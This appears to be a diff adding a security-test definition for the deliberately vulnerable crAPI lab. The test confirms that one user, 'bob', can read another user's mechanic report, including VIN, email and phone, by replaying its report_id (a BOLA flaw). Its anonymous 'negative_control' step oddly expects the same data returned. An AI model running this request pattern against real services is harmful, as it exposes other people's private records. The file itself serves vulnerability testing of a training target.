@@ -1,0 +1,82 @@
+# crAPI challenge 2: GET /workshop/api/mechanic/mechanic_report?report_id=N returns any user's mechanic
+# report (BOLA). Read-only: the owner's report was filed by crapi.sh through crAPI's own "contact mechanic"
+# form, with an unguessable problem description; the owner reads it back from its own service requests.
+format = "vf.test/1"
+
+[test]
+id = "crapi.c2.mechanic-report-bola"
+kind = "test"
+title = "Another user reads a mechanic report by its id"
+oracle_class = "canary_cross_principal"
+vuln_type = "bola"
+claim = "{attacker} reads {owner}'s mechanic report (problem description, VIN, email, phone) through GET /workshop/api/mechanic/mechanic_report?report_id={{id}}"
+attacker = { kind = "other_tenant", principal = "{attacker}" }
+victim = "{owner}"
+asset = { resource = "mechanic_report", owner = "{owner}" }
+claimed = "read:mechanic_report@{owner}"
+
+[params]
+owner = { type = "principal", value = "alice" }
+attacker = { type = "principal", value = "bob" }
+api = { type = "door", value = "api" }
+
+[[step]]
+id = "owner-vehicle"
+role = "setup"
+as = "{owner}"
+door = "{api}"
+method = "GET"
+path = "/identity/api/v2/vehicle/vehicles"
+capture = { vin = "$[0].vin" }
+require = { status = [200] }
+
+[[step]]
+id = "owner-service-requests"
+role = "setup"
+as = "{owner}"
+door = "{api}"
+method = "GET"
+path = "/workshop/api/merchant/service_requests/{vin}"
+capture = { report_id = "$.service_requests[0].id", details = "$.service_requests[0].problem_details" }
+require = { status = [200] }
+
+[[step]]
+id = "baseline"
+role = "baseline"
+as = "{owner}"
+door = "{api}"
+method = "GET"
+path = "/workshop/api/mechanic/mechanic_report"
+query = { report_id = "{report_id}" }
+expect = { oracle = "value_present", value = "{details}" }
+
+[[step]]
+id = "other-user-reads"
+role = "crossing"
+as = "{attacker}"
+door = "{api}"
+method = "GET"
+path = "/workshop/api/mechanic/mechanic_report"
+query = { report_id = "{report_id}" }
+expect = { oracle = "value_present", value = "{details}" }
+
+[[step]]
+id = "anonymous"
+role = "negative_control"
+as = "anonymous"
+door = "{api}"
+method = "GET"
+path = "/workshop/api/mechanic/mechanic_report"
+query = { report_id = "{report_id}" }
+expect = { oracle = "value_present", value = "{details}" }
+
+[impact]
+level = "observed"
+confidentiality = "low"
+integrity = "none"
+availability = "none"
+subsequent = { confidentiality = "none", integrity = "none", availability = "none" }
+
+[replay]
+clean_sessions = 2
+attempts = 1
